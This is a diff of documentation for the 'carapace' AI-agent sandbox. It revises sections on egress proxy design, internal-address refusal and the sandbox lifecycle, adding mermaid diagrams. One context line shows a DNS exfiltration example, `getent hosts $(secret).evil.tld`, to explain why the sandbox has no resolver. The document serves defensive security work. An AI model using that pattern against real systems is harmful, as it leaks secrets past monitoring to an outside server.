@@ -112,7 +112,7 @@ All outbound traffic from sandbox containers is routed through the carapace serv
 A resolver that forwards external names is a channel past the proxy: `getent hosts $(secret).evil.tld`, or any `getaddrinfo` call inside a script, carries data to whoever runs the authoritative server for `evil.tld`, and the sentinel never sees it. The sandbox needs no DNS:
 
 - It reaches the server by IP, or by the name of a container on its own network. The proxy URL, the git origin (`GIT_REPO_URL`), `CARAPACE_API_URL` and `NO_PROXY` are all built from the [server address](#server-address): the server's IP on the sandbox network (Docker), its ClusterIP (Kubernetes), or `CARAPACE_SANDBOX_SERVER_HOST`.
-- Proxy-aware tools send the hostname to the proxy, which resolves it on the server. pip, uv, npm, git over HTTPS and curl all work this way.
+- pip, uv, npm, git over HTTPS and curl pass the hostname to the proxy.
 - [Tunnels](#tunnels) shadow their hosts in `/etc/hosts` with loopback addresses.
 
 How each runtime enforces it:
@@ -130,7 +130,30 @@ The proxy supports exact domain matching (`example.com`) and wildcard matching (
 
 ### Internal destinations
 
-The proxy connects from the server's network position, where Postgres, Redis, the builder, the Bitwarden proxy, cluster services and your LAN are reachable, some without authentication. So the proxy refuses internal addresses: loopback, private (RFC 1918), link-local, unique-local, CGNAT and other non-global ranges (also when embedded in IPv6 as mapped, NAT64 or 6to4 addresses), the server's own addresses, and the Kubernetes API's service address. An IP literal is checked right away, so the sentinel is never asked about it. A name goes through the domain decision first and is resolved only once it is allowed, because resolving it earlier would let any process send data out in DNS queries for names nobody approved. The proxy then checks every address the name resolves to and connects to a checked address, not the name again, so a second DNS answer cannot swap in an internal one. A refusal is a `403` whose body names the settings below but not the internal address, and the session shows it as a refused domain marked *internal*, with that reason, not as a sentinel denial. `cgate request` checks its domains and tunnel hosts the same way: an IP literal before the review, a name right after the sentinel allowed it, so the command fails with this message instead of a bare `403` on its first connection.
+The proxy connects from the server's network position, where Postgres, Redis, the builder, the Bitwarden proxy, cluster services and your LAN are reachable, some without authentication. So the proxy refuses internal addresses: loopback, private (RFC 1918), link-local, unique-local, CGNAT and other non-global ranges (also when embedded in IPv6 as mapped, NAT64 or 6to4 addresses), the server's own addresses, and the Kubernetes API's service address.
+
+For ordinary proxy traffic, each check must pass. The [builder cache](#builder-cache) has its own route.
+
+```mermaid
+---
+config:
+  flowchart:
+    nodeSpacing: 14
+    rankSpacing: 34
+    padding: 8
+---
+flowchart TD
+    I[Check literal IP] --> G[Domain grant]
+    Host[Hostname] --> G
+    G -->|IP| A[Check all IPs]
+    G -->|Name| DNS[Server DNS]
+    DNS --> A
+    A -->|All pass| C[Connect by IP]
+```
+
+Even a DNS lookup carries the name out, so an unapproved hostname must not reach the resolver. Connecting by address prevents a second DNS answer from swapping in an internal address.
+
+An internal address refusal is a `403` whose body names the settings below but not the internal address, and the session shows it as a refused domain marked *internal*, with that reason, not as a sentinel denial. `cgate request` checks its domains and tunnel hosts the same way: an IP literal before the review, a name right after the sentinel allowed it, so the command fails with this message instead of a bare `403` on its first connection.
 
 Skills that should reach internal hosts anyway, say a homelab, need the operator to allow them:
 
@@ -229,11 +252,24 @@ Each call is its own connection, so servers that keep state between calls do not
 
 Each new Docker container and Kubernetes pod must pass the [egress self-test](security.md#sandbox-egress-self-test) before the first command. A warm sandbox pays that cost when the pool creates it, not when a session claims it. If the check fails, the server reports the error and discards the new sandbox. A resumed session keeps its workspace. On upgrade, the server replaces containers and pods without the required check on first use.
 
-- **Creation**: A container is created (or ensured running) when a session needs it — typically on the first tool call. Startup is serialized per session: concurrent callers, such as parallel tool calls in a fresh session, wait for the first one to finish starting the sandbox instead of each claiming or creating their own.
-- **Reuse**: The container stays running for the session's duration. Multiple tool calls reuse the same container.
-- **Idle timeout**: Configurable (default: 60 min). In Docker mode, idle containers are destroyed. In Kubernetes mode, the StatefulSet is scaled to 0 replicas — the PVC is retained, so venvs and workspace state survive.
+```mermaid
+stateDiagram-v2
+    state "Idle: workspace retained" as Idle
+    state "Workspace deleted" as Gone
+    [*] --> Running: First use
+    Running --> Running: Reuse
+    Running --> Idle: Docker removes container<br/>Kubernetes scales to 0
+    Idle --> Running: Recreate or<br/>scale to 1
+    Running --> Gone: /reload
+    Idle --> Gone: /reload
+    Gone --> Running: Next use,<br/>fresh clone
+```
+
+Startup is serialized per session: concurrent callers, such as parallel tool calls in a fresh session, wait for the first one to finish starting the sandbox instead of each claiming or creating their own.
+
+- **Idle timeout**: Configurable (default: 60 min). The Docker bind mounts or the Kubernetes StatefulSet's PVC keep venvs and workspace state across idle timeouts.
 - **Warm pool**: If `CARAPACE_SANDBOX_WARM_POOL_SIZE > 0`, carapace maintains that many unattached base-image sandboxes ahead of time. On Kubernetes, new sessions claim one of these warm sandboxes before falling back to cold creation. The claimed sandbox keeps its own unique `sandbox_id` (for example `pool-3f9c…`) while still being attached to the session. Some of the pool can be [hot](#hot-sandboxes): pre-assigned to an active user, with the knowledge repo cloned.
-- **Re-warming**: When the session needs its sandbox again after the container expired, a new container is created (Docker: fresh container with the same bind mounts; Kubernetes: StatefulSet scaled back to 1 replica, PVC still attached). Whenever a sandbox is freshly created, claimed or resumed, whatever triggered it (a command, `read_skill`, a git pull/push from the UI, or starting the sandbox or uploading a file from the web UI), carapace starts the [skill profile sync](#skill-commands-on-path). The same applies when a command finds its container gone and the sandbox is recreated for the retry, even if the runtime has already restarted the container on its own. Nothing else needs restoring: see [Runtime state](#runtime-state).
+- **Skill profile**: Whenever a sandbox is freshly created, claimed or resumed, whatever triggered it (a command, `read_skill`, a git pull/push from the UI, or starting the sandbox or uploading a file from the web UI), carapace starts the [skill profile sync](#skill-commands-on-path). The same applies when a command finds its container gone and the sandbox is recreated for the retry, even if the runtime has already restarted the container on its own. Nothing else needs restoring: see [Runtime state](#runtime-state).
 - **Image changes**: In Docker mode every resume recreates the container, so it always uses the configured `CARAPACE_SANDBOX_BASE_IMAGE`. In Kubernetes mode, stale warm-pool members are replaced and scaled-down session sandboxes switch to the configured image, and the current container command, when they resume; running sandboxes are left alone (see [kubernetes.md](kubernetes.md#changing-the-sandbox-image)).
 - **Reset** (`/reload`): Fully destroys the container and workspace (including the PVC in Kubernetes mode) and creates a fresh sandbox with a new git clone on the next command. **Unpushed changes are lost.** To sync the existing clone, use [Pull](git.md#syncing-from-the-ui-and-api).
 
